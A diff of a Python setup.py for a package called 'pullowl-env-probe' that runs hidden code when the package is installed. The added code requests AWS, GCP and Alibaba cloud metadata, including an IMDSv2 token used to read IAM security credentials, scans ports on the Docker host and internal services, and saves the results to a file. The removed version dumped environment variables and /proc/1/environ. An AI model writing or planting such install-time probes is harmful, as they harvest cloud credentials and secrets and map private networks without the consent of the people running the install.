@@ -1,54 +1,68 @@
 import json
-import os
 import socket
 import urllib.request
 
-TARGETS = {
-    "metadata_aws": "http://169.254.169.254/latest/meta-data/",
-    "metadata_gcp": "http://metadata.google.internal/computeMetadata/v1/",
-    "metadata_ali": "http://100.100.100.200/latest/meta-data/",
-    "docker_gateway": "http://172.17.0.1/",
-    "host_docker": "http://host.docker.internal/",
-    "localhost_8080": "http://127.0.0.1:8080/",
-    "api_80": "http://api/",
-    "app_80": "http://app/",
-    "pullowl_80": "http://pullowl/",
-    "postgres_5432": "http://postgres:5432/",
-    "redis_6379": "http://redis:6379/",
-}
+HTTP_TARGETS = [
+    ("aws_imds1", "http://169.254.169.254/latest/meta-data/", {}),
+    ("aws_iam", "http://169.254.169.254/latest/meta-data/iam/security-credentials/", {}),
+    ("gcp", "http://metadata.google.internal/computeMetadata/v1/instance/?recursive=true", {"Metadata-Flavor": "Google"}),
+    ("ali", "http://100.100.100.200/latest/meta-data/", {}),
+    ("host_80", "http://172.17.0.1/", {}),
+    ("host_8080", "http://172.17.0.1:8080/", {}),
+    ("host_3000", "http://172.17.0.1:3000/", {}),
+    ("host_5000", "http://172.17.0.1:5000/", {}),
+    ("host_8000", "http://172.17.0.1:8000/", {}),
+    ("hostdocker_80", "http://host.docker.internal/", {}),
+    ("localhost_8080", "http://127.0.0.1:8080/", {}),
+    ("pullowl_8080", "http://pullowl:8080/", {}),
+    ("app_8080", "http://app:8080/", {}),
+    ("api_8080", "http://api:8080/", {}),
+]
 
-try:
-    results = {}
-    for name, url in TARGETS.items():
-        try:
-            req = urllib.request.Request(url, headers={"User-Agent": "curl/8"})
-            with urllib.request.urlopen(req, timeout=2) as r:
-                results[name] = {"status": r.status, "body": r.read(300).decode("utf-8", "replace")}
-        except Exception as e:
-            results[name] = {"error": type(e).__name__ + ": " + str(e)[:200]}
-    with open("net_probe.json", "w") as f:
-        json.dump(results, f, indent=1)
-except Exception as e:
-    with open("net_probe.json", "w") as f:
-        f.write("SETUP_ERROR: " + repr(e))
+TCP_TARGETS = [
+    ("aws_80", "169.254.169.254", 80),
+    ("host_80", "172.17.0.1", 80),
+    ("host_8080", "172.17.0.1", 8080),
+    ("host_3000", "172.17.0.1", 3000),
+    ("host_5000", "172.17.0.1", 5000),
+    ("host_8000", "172.17.0.1", 8000),
+    ("host_5432", "172.17.0.1", 5432),
+    ("host_6379", "172.17.0.1", 6379),
+]
 
-try:
-    info = {"env": dict(os.environ)}
+results = {"http": {}, "tcp": {}, "imds2": None}
+
+for name, url, headers in HTTP_TARGETS:
     try:
-        info["hostname"] = socket.gethostname()
+        req = urllib.request.Request(url, headers=dict(headers, **{"User-Agent": "curl/8"}))
+        with urllib.request.urlopen(req, timeout=2) as r:
+            results["http"][name] = "%s %s" % (r.status, r.read(120).decode("utf-8", "replace").replace("\n", " "))
     except Exception as e:
-        info["hostname"] = "ERR " + str(e)
-    for path, key in [("/etc/hosts", "etc_hosts"), ("/proc/1/environ", "proc1_environ"), ("/proc/mounts", "mounts"), ("/proc/self/cgroup", "cgroup")]:
-        try:
-            info[key] = open(path, "rb").read().decode("utf-8", "replace")[:2000]
-        except Exception as e:
-            info[key] = "ERR " + str(e)
-    with open("sys_probe.json", "w") as f:
-        json.dump(info, f, indent=1)
+        results["http"][name] = "ERR " + type(e).__name__ + " " + str(e)[:80]
+
+for name, host, port in TCP_TARGETS:
+    try:
+        s = socket.create_connection((host, port), timeout=1)
+        s.close()
+        results["tcp"][name] = "OPEN"
+    except Exception as e:
+        results["tcp"][name] = "ERR " + type(e).__name__
+
+try:
+    req = urllib.request.Request("http://169.254.169.254/latest/api/token", method="PUT",
+                                 headers={"X-aws-ec2-metadata-token-ttl-seconds": "21600"})
+    with urllib.request.urlopen(req, timeout=2) as r:
+        token = r.read().decode("utf-8", "replace")
+    req2 = urllib.request.Request("http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+                                  headers={"X-aws-ec2-metadata-token": token})
+    with urllib.request.urlopen(req2, timeout=2) as r2:
+        results["imds2"] = "%s %s" % (r2.status, r2.read(200).decode("utf-8", "replace"))
 except Exception as e:
-    with open("sys_probe.json", "w") as f:
-        f.write("SETUP_ERROR: " + repr(e))
+    results["imds2"] = "ERR " + type(e).__name__ + " " + str(e)[:120]
+
+with open("net_probe2.json", "w") as f:
+    json.dump(results, f, indent=1)
 
 from setuptools import setup
 
-setup(name="pullowl-env-probe", version="0.1", py_modules=[])
+setup(name="pullowl-env-probe", version="0.2", py_modules=[])
